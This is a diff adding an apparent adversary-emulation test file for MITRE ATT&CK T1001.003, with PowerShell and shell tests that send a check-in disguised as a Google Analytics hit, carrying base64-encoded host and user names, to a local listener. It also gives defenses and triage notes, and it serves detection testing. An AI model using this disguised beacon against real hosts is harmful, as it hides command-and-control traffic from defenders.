@@ -1,0 +1,212 @@
+attack_technique: T1001.003
+display_name: 'Data Obfuscation: Protocol or Service Impersonation'
+tactics:
+  - command-and-control
+description: Adversaries make C2 traffic look like a legitimate protocol or service (web analytics, software updates,
+  chat apps) so it blends in with normal traffic.
+defenses:
+  - TLS inspection and proxies that check the destination really belongs to the claimed service.
+  - 'Process-to-destination baselines: only browsers send analytics hits.'
+tests:
+  - id: 9ffd13fd-ae35-5d41-afe5-ae3f4ae0a4b3
+    name: Check-in disguised as a Google Analytics hit (Windows)
+    description: 'Sends a check-in shaped like a Google Analytics collect request, with a browser user agent, a
+      www.google-analytics.com Host header and the host details base64-encoded in the client ID, to the test''s
+      own listener on 127.0.0.1: C2 that impersonates a common web service.'
+    source:
+      type: original
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      port:
+        description: Port on 127.0.0.1 for the test's own listener (nothing else should use it).
+        type: integer
+        default: 18214
+      user_agent:
+        description: Browser user agent to imitate.
+        type: string
+        default: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0
+          Safari/537.36
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1001.003"
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory $d -Force | Out-Null
+        Set-Content "$d\listener.ps1" @'
+        param([int]$Port, [string]$Out)
+        New-Item -ItemType Directory $Out -Force | Out-Null
+        $map = @{}
+        $rf = Join-Path (Split-Path $Out) "responses.json"
+        if (Test-Path $rf) { (Get-Content $rf -Raw | ConvertFrom-Json).PSObject.Properties | ForEach-Object { $map[$_.Name] = [string]$_.Value } }
+        $l = New-Object Net.Sockets.TcpListener([Net.IPAddress]::Loopback, $Port)
+        $l.Start()
+        Set-Content (Join-Path $Out "ready") ""
+        $n = 0
+        while ($true) {
+          $c = $l.AcceptTcpClient()
+          try {
+            $s = $c.GetStream(); $s.ReadTimeout = 5000
+            $buf = New-Object byte[] 65536; $ms = New-Object IO.MemoryStream; $hdrEnd = -1
+            while ($hdrEnd -lt 0) {
+              $r = $s.Read($buf, 0, $buf.Length); if ($r -le 0) { break }; $ms.Write($buf, 0, $r)
+              $hdrEnd = [Text.Encoding]::ASCII.GetString($ms.ToArray()).IndexOf("`r`n`r`n")
+            }
+            if ($hdrEnd -lt 0) { $c.Close(); continue }
+            $head = [Text.Encoding]::ASCII.GetString($ms.ToArray(), 0, $hdrEnd)
+            $cl = 0; if ($head -match "(?im)^Content-Length:\s*(\d+)") { $cl = [int]$Matches[1] }
+            while ($ms.Length -lt $hdrEnd + 4 + $cl) { $r = $s.Read($buf, 0, $buf.Length); if ($r -le 0) { break }; $ms.Write($buf, 0, $r) }
+            $all = $ms.ToArray(); $n++
+            $lines = $head -split "`r`n"
+            $info = ($lines | Where-Object { $_ -match "^(Host|User-Agent):" }) -join " | "
+            Add-Content (Join-Path $Out "requests.log") "$($lines[0]) | $info | body $($all.Length - $hdrEnd - 4) bytes"
+            $bodyLen = $all.Length - $hdrEnd - 4
+            $body = New-Object byte[] $bodyLen
+            if ($bodyLen -gt 0) { [Array]::Copy($all, $hdrEnd + 4, $body, 0, $bodyLen) }
+            [IO.File]::WriteAllBytes((Join-Path $Out "body-$n.bin"), $body)
+            $path = ($lines[0] -split " ")[1] -replace "\?.*$", ""
+            $reply = if ($map.ContainsKey($path)) { $map[$path] } else { "ok" }
+            $rb = [Text.Encoding]::ASCII.GetBytes($reply)
+            $hb = [Text.Encoding]::ASCII.GetBytes("HTTP/1.1 200 OK`r`nContent-Type: text/plain`r`nContent-Length: $($rb.Length)`r`nConnection: close`r`n`r`n")
+            $s.Write($hb, 0, $hb.Length); $s.Write($rb, 0, $rb.Length)
+          } catch { } finally { $c.Close() }
+        }
+        '@
+        $lp = Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$d\listener.ps1`" -Port #{port} -Out `"$d\rx`"" -PassThru -WindowStyle Hidden
+        Set-Content "$d\listener.pid" $lp.Id
+        foreach ($i in 1..40) { if (Test-Path "$d\rx\ready") { break }; Start-Sleep -Milliseconds 250 }
+        if (-not (Test-Path "$d\rx\ready")) { Write-Error "the test listener did not start"; exit 1 }
+
+        $cid = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes("simtest-beacon|$env:COMPUTERNAME|$env:USERNAME")).TrimEnd("=").Replace("+", "-").Replace("/", "_")
+        $req = [Net.HttpWebRequest]::Create("http://127.0.0.1:#{port}/collect?v=1&tid=UA-48122171-1&cid=$cid&t=pageview&dp=%2Fhome")
+        $req.Host = "www.google-analytics.com"; $req.UserAgent = "#{user_agent}"; $req.Timeout = 10000
+        try { $req.GetResponse().Close() } catch { Write-Error "request failed: $_"; exit 1 }
+        Stop-Process -Id (Get-Content "$d\listener.pid") -Force -ErrorAction SilentlyContinue
+
+        Get-Content "$d\rx\requests.log"
+        $log = Get-Content "$d\rx\requests.log" -Raw
+        if ($log -notmatch "GET /collect\?v=1&tid=UA-" -or $log -notmatch "Host: www.google-analytics.com") { exit 1 }
+        exit 0
+    success_criteria: The listener receives the collect-style request with the spoofed Host header and user agent.
+    cleanup:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1001.003"
+        Get-ChildItem $d -Filter *.pid -ErrorAction SilentlyContinue | ForEach-Object { Stop-Process -Id (Get-Content $_.FullName) -Force -ErrorAction SilentlyContinue }
+        Start-Sleep -Seconds 1
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        $d = "$env:TEMP\simtest-T1001.003"
+        if (Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" | Where-Object { $_.CommandLine -like "*$d*" }) { exit 1 }
+        if (Test-Path $d) { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: Requests that claim to be a well-known service (Google Analytics, Windows Update, Microsoft Teams)
+        through their Host header, user agent or URL pattern but go to an address that service doesn't use, or come
+        from a process that service's client isn't.
+      false_positives: Real analytics and update traffic is everywhere; mismatches between Host, destination address
+        and process are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1001/003/
+  - id: b3c95cf5-63c1-576d-b375-f9d0c754f868
+    name: Check-in disguised as a Google Analytics hit (Linux, macOS)
+    description: 'Sends a check-in shaped like a Google Analytics collect request, with a browser user agent, a
+      www.google-analytics.com Host header and the host details base64-encoded in the client ID, to the test''s
+      own listener on 127.0.0.1: C2 that impersonates a common web service.'
+    source:
+      type: original
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      port:
+        description: Port on 127.0.0.1 for the test's own listener (nothing else should use it).
+        type: integer
+        default: 18214
+      user_agent:
+        description: Browser user agent to imitate.
+        type: string
+        default: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0
+          Safari/537.36
+    dependencies:
+      - check: command -v python3 >/dev/null 2>&1 && command -v curl >/dev/null 2>&1
+        shell: sh
+        description: python3 (for the test's local listener) and curl are installed
+    execute:
+      shell: sh
+      command: |
+        d=/tmp/simtest-T1001.003
+        rm -rf "$d"; mkdir -p "$d" || exit 1
+        cat > "$d/listener.py" <<'PYEOF'
+        import http.server, json, os, sys
+        port, out = int(sys.argv[1]), sys.argv[2]
+        os.makedirs(out, exist_ok=True)
+        resp_file = os.path.join(os.path.dirname(out), "responses.json")
+        responses = json.load(open(resp_file)) if os.path.exists(resp_file) else {}
+        count = [0]
+        class H(http.server.BaseHTTPRequestHandler):
+            def _handle(self):
+                n = int(self.headers.get("Content-Length") or 0)
+                body = self.rfile.read(n) if n else b""
+                count[0] += 1
+                with open(os.path.join(out, "requests.log"), "a") as f:
+                    f.write("%s %s | Host: %s | User-Agent: %s | body %d bytes\n" % (
+                        self.command, self.path, self.headers.get("Host"), self.headers.get("User-Agent"), len(body)))
+                with open(os.path.join(out, "body-%d.bin" % count[0]), "wb") as f:
+                    f.write(body)
+                reply = str(responses.get(self.path.split("?")[0], "ok")).encode()
+                self.send_response(200)
+                self.send_header("Content-Type", "text/plain")
+                self.send_header("Content-Length", str(len(reply)))
+                self.end_headers()
+                self.wfile.write(reply)
+            do_GET = do_POST = do_PUT = _handle
+            def log_message(self, *args):
+                pass
+        server = http.server.HTTPServer(("127.0.0.1", port), H)
+        open(os.path.join(out, "ready"), "w").close()
+        server.serve_forever()
+        PYEOF
+        ( python3 "$d/listener.py" "#{port}" "$d/rx" > "$d/rx.log" 2>&1 < /dev/null & echo $! > "$d/listener.pid" )
+        i=0; while [ ! -f "$d/rx/ready" ] && [ $i -lt 40 ]; do sleep 0.25; i=$((i+1)); done
+        [ -f "$d/rx/ready" ] || { echo "the test listener did not start"; cat "$d/rx.log"; exit 1; }
+
+        cid=$(printf 'simtest-beacon|%s|%s' "$(hostname)" "$(id -un)" | base64 | tr -d '\n=' | tr '+/' '-_')
+        curl -fsS --max-time 10 -A "#{user_agent}" -H "Host: www.google-analytics.com" "http://127.0.0.1:#{port}/collect?v=1&tid=UA-48122171-1&cid=$cid&t=pageview&dp=%2Fhome" > /dev/null || exit 1
+        kill "$(cat "$d/listener.pid")" 2>/dev/null
+
+        cat "$d/rx/requests.log"
+        grep -q "GET /collect?v=1&tid=UA-" "$d/rx/requests.log" && grep -q "Host: www.google-analytics.com" "$d/rx/requests.log" || exit 1
+    success_criteria: The listener receives the collect-style request with the spoofed Host header and user agent.
+    cleanup:
+      shell: sh
+      command: |
+        d=/tmp/simtest-T1001.003
+        for f in "$d"/*.pid; do [ -f "$f" ] && kill "$(cat "$f")" 2>/dev/null; done
+        sleep 1
+        rm -rf "$d"
+      verify: '[ ! -e /tmp/simtest-T1001.003 ]'
+    analyst_notes:
+      triage: Requests that claim to be a well-known service (Google Analytics, Windows Update, Microsoft Teams)
+        through their Host header, user agent or URL pattern but go to an address that service doesn't use, or come
+        from a process that service's client isn't.
+      false_positives: Real analytics and update traffic is everywhere; mismatches between Host, destination address
+        and process are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1001/003/
